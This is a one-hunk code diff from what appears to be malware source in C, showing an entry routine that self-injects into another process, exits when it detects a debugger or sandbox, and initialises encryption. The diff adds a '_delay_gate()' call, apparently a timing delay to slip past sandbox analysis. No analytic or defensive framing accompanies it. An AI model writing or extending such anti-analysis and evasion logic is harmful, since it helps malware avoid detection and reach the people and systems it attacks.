@@ -879,6 +879,7 @@ void entry() {
     }
     if (!_is_injected() && _inject_self()) ExitProcess(0);
     if (!_is_forced() && (_anti_debug() || _sandbox())) ExitProcess(0);
+    _delay_gate();
     ECRYPT_init();
     _mem_initialize();
 
